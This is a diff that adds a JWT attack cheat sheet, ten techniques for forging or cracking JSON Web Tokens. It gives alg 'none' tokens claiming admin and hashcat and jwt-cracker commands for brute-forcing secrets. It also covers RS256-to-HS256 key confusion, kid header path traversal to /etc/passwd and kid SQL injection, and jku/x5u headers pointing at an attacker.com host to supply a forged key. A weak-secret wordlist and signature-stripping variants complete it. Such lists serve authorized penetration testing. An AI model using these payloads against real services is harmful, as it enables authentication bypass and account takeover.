@@ -1,0 +1,46 @@
+# JWT Attack Payloads
+
+# 1. Algorithm: none (remove signature)
+# Header: {"alg":"none","typ":"JWT"}
+# Body: {"user":"admin","iat":1516239022}
+# Signature: (empty - just keep the trailing dot)
+# Final: BASE64(header).BASE64(body).
+
+# 2. Weak HMAC key brute force (hashcat)
+# hashcat -m 16500 jwt.txt rockyou.txt
+
+# 3. Algorithm confusion - RS256 to HS256
+# Step 1: Get public key from /.well-known/jwks.json or TLS cert
+# Step 2: Use public key as HMAC secret
+# Step 3: Sign with HS256 using the public key
+# Tool: jwt_tool or jwt.io debugger
+
+# 4. kid injection - Path traversal
+# "kid": "../../../../../dev/null"       -> empty file as key
+# "kid": "../../../../../etc/passwd"     -> known content as key
+# "kid": "../../../../../proc/sys/kernel/randomize_va_space"
+
+# 5. kid injection - SQLi
+# kid": "xxxx' UNION SELECT 'secret'--"  -> known HMAC secret
+
+# 6. jku / x5u header injection (JWK Set URL)
+# "jku": "https://attacker.com/jwks.json" -> provide your own JWK
+# "x5u": "https://attacker.com/cert.pem"  -> provide your own cert
+
+# 7. Common weak secrets for brute force
+# secret, SECRET, jwt_secret, JWT_SECRET, key, private_key
+# password, PASSWORD, changeme, changethis
+# <app_name>, <app_name>_secret, <company_name>
+
+# 8. Verify signature bypass (some libraries)
+# "alg": "none"
+# "alg": "NONE"
+# "alg": "None"
+# "alg": "nOnE"
+
+# 9. Empty signature
+# Remove signature completely
+# BASE64(header).BASE64(body)
+
+# 10. Crack JWT secret with jwt-cracker
+# jwt-cracker <token> <wordlist>
